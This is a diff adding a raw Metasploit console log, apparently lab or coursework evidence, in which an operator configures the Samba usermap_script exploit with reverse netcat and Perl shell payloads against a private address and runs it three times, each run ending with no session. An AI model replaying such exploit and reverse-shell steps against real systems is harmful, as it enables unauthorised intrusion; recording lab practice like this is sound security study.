@@ -1,0 +1,46 @@
+[1m[34m[*][0m Spooling to file /root/cw_evidence/msf_samba_usermap.txt...
+[4mmsf6[0m [0m> spool /root/cw_evidence/msf_samba_usermap.txt
+[0m[1m[34m[*][0m Spooling to file /root/cw_evidence/msf_samba_usermap.txt...
+[4mmsf6[0m [0m> use exploit/multi/samba/usermap_script
+[0m[1m[34m[*][0m No payload configured, defaulting to cmd/unix/reverse_netcat
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> use exploit/multi/samba/usermap_script
+[0m[1m[34m[*][0m Using configured payload cmd/unix/reverse_netcat
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set RHOSTS 192.168.64.6
+[0mRHOSTS => 192.168.64.6
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set RHOSTS 192.168.64.6
+[0mRHOSTS => 192.168.64.6
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set RPORT 139
+[0mRPORT => 139
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> S[Kset LHOST [K 192.168.170.128
+[0mLHOST => 192.168.170.128
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LPORT 4444
+[0mLPORT => 4444
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set THREADS 5
+[0m[1m[33m[!][0m Unknown datastore option: THREADS.
+THREADS => 5
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set THREADS 5
+[0mTHREADS => 5
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> exploit
+[0m
+[1m[34m[*][0m Started reverse TCP handler on 192.168.170.128:4444 
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set RPORT 445
+[0mRPORT => 445
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LPORT 4444
+[0mLPORT => 4444
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LPORT 4444[PRPORT 445[P[P[P[P[P[Pexploit
+[0m
+[1m[34m[*][0m Started reverse TCP handler on 192.168.170.128:4444 
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set PAYLOAD cmd/unix/reverse_perl
+[0mPAYLOAD => cmd/unix/reverse_perl
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LHOST 192.168.170.128
+[0mLHOST => 192.168.170.128
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> set LPORT 4444
+[0mLPORT => 4444
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> exploit
+[0m
+[1m[34m[*][0m Started reverse TCP handler on 192.168.170.128:4444 
+[1m[34m[*][0m Exploit completed, but no session was created.
+[4mmsf6[0m exploit([1m[31mmulti/samba/usermap_script[0m) [0m> exit 
+[0m
